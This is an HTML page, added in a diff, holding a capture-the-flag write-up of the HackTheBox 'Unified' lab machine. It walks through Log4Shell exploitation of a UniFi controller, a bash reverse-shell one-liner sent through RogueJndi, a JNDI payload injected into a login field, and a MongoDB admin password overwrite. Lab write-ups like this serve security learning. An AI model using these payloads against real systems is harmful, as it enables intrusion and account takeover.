@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; img-src 'self'; font-src 'self'; base-uri 'none'; form-action 'none'">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Unified | Notes from the lab</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+  <header class="nav">
+    <a class="brand" href="../../index.html"><span class="brand-mark">◈</span> Hugo Nunes</a>
+  </header>
+  <article class="article">
+    <a class="back" href="../../labs.html">← Back to the side quests</a>
+    <h1>Unified</h1>
+    <div class="meta">
+      <span class="platform">HTB</span>
+      <span class="diff diff-easy">Very Easy</span>
+      <span class="tl-date">Linux</span>
+      <span class="tier">Starting Point · Tier 2</span>
+      <span class="tl-date">26 December 2026</span>
+      
+    </div>
+    <blockquote>
+<p><strong>TL;DR:</strong> UniFi on 8443 → Log4Shell (CVE-2021-44228) over LDAP → reverse shell as unifi → reset the admin password in MongoDB → log in as UniFi admin → root SSH password sitting in the controller settings → root</p>
+<p><strong>Note:</strong> The machine was respawned along the way, so the target IP (<code>10.129.x.x</code>) and my VPN IP (<code>10.10.x.x</code>) are not the same in every screenshot and command.</p>
+</blockquote>
+<h2>Enumeration</h2>
+<pre><code class="language-shell">sudo nmap -sV -sC &lt;IP&gt;
+[sudo] password for kali: 
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-27 12:11 +0000
+Nmap scan report for 10.129.96.149
+Host is up (0.089s latency).
+Not shown: 996 closed tcp ports (reset)
+PORT     STATE SERVICE         VERSION
+22/tcp   open  ssh             OpenSSH 8.2p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+6789/tcp open  ibm-db2-admin?
+8080/tcp open  http            Apache Tomcat (language: en)
+|_http-open-proxy: Proxy might be redirecting requests
+|_http-title: Did not follow redirect to /manage
+8443/tcp open  ssl/nagios-nsca Nagios NSCA
+|_http-title: Did not follow redirect to /manage
+| ssl-cert: Subject: commonName=UniFi/organizationName=Ubiquiti Inc./stateOrProvinceName=New York/countryName=US
+| Not valid before: 2021-12-30T21:37:24
+|_Not valid after:  2024-04-03T21:37:24
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</code></pre>
+<p>Port 8080 redirected to:</p>
+<pre><code>https://10.129.92.128:8443/manage
+</code></pre>
+<p><img alt="Pasted image 20261227125055" src="img/unified-pasted-image-20261227125055.png"></p>
+<p>The UniFi version (6.4.54) is affected by Log4Shell, CVE-2021-44228:</p>
+<p>https://github.com/puzzlepeaches/Log4jUnifi</p>
+<p><img alt="Pasted image 20261227125409" src="img/unified-pasted-image-20261227125409.png"></p>
+<p>To test whether the target is vulnerable, start tcpdump and listen for requests on port 389:</p>
+<p><img alt="Pasted image 20261227131557" src="img/unified-pasted-image-20261227131557.png"></p>
+<p>Why port 389? It's the port for LDAP, and connections made over port 389 are <strong>unencrypted</strong>.</p>
+<pre><code class="language-shell">git clone https://github.com/veracode-research/rogue-jndi
+cd rogue-jndi
+</code></pre>
+<p>If you don't have maven installed:</p>
+<pre><code class="language-shell">sudo apt install maven
+mvn package
+</code></pre>
+<p>Base64-encode the reverse shell command:</p>
+<pre><code class="language-shell">echo 'bash -c "bash -i &gt;&amp; /dev/tcp/&lt;IP&gt;/4444 0&gt;&amp;1"' | base64
+</code></pre>
+<p>It gives you a base64 string.</p>
+<p>Start RogueJndi with that string:</p>
+<pre><code>java -jar target/RogueJndi-1.1.jar --command "bash -c {echo,YmFz...}|{base64,-d}|{bash,-i}" --hostname 10.10.15.56
+</code></pre>
+<p>And start a listener:</p>
+<pre><code>nc -lvp 4444
+</code></pre>
+<p>Send the payload in Burp, in the <code>remember</code> field of the login request:</p>
+<pre><code>remember "${jndi:ldap://10.10.15.56:1389/o=tomcat}"
+</code></pre>
+<p>When you get the shell, the user flag is at:</p>
+<pre><code>cat /home/michael/user.txt
+</code></pre>
+<h2>Foothold</h2>
+<p>Looking at the running processes, there's a MongoDB on port 27117:</p>
+<pre><code>unifi@unified:/usr/lib/unifi$ ps aux
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+unifi         67  0.2  4.1 1103748 85256 ?       Sl   12:07   0:17 bin/mongod --dbpath /usr/lib/unifi/data/db --port 27117 --unixSocketPrefix /usr/lib/unifi/run --logRotate reopen --logappend --logpath /usr/lib/unifi/logs/mongod.log --pidfilepath /usr/lib/unifi/run/mongod.pid --bind_ip 127.0.0.1
+</code></pre>
+<p>Query the DB for the admin account:</p>
+<pre><code>mongo --port 27117 ace --eval "db.admin.find().forEach(printjson);"
+</code></pre>
+<p>Create a new password hash:</p>
+<pre><code>mkpasswd -m sha-512 &lt;NewPassword&gt;
+</code></pre>
+<p>Update MongoDB with the new hash:</p>
+<pre><code>mongo --port 27117 ace --eval 'db.admin.update({"_id":ObjectId("&lt;Paste&gt;")},{$set:{"x_shadow":"&lt;Paste Here New Hash&gt;"}})'
+</code></pre>
+<p>Log into the UniFi web UI with:</p>
+<ul>
+<li><strong>Username</strong>: administrator</li>
+<li><strong>Password</strong>: NewPassword</li>
+</ul>
+<h2>Privilege escalation</h2>
+<p>Go to Settings in the UniFi Network app and read the root password under device authentication:</p>
+<p><img alt="Pasted image 20261227141013" src="img/unified-pasted-image-20261227141013.png"></p>
+<pre><code>root@unified:~# cat root.txt
+</code></pre>
+<h2>Where I got stuck</h2>
+<p>I was stuck for a while trying to brute-force my way onto the machine, but in this case I just needed to google for an existing exploit.</p>
+<h2>Lessons learned</h2>
+<ul>
+<li><strong>For a defender:</strong> keep Log4j and the UniFi controller patched — CVE-2021-44228 (Log4Shell) is critical and has public exploit code.</li>
+<li><strong>For me:</strong> don't brute-force by reflex. Sometimes the smart move is to stop and search for an already-known vulnerability first.</li>
+</ul>
+  </article>
+</body>
+</html>
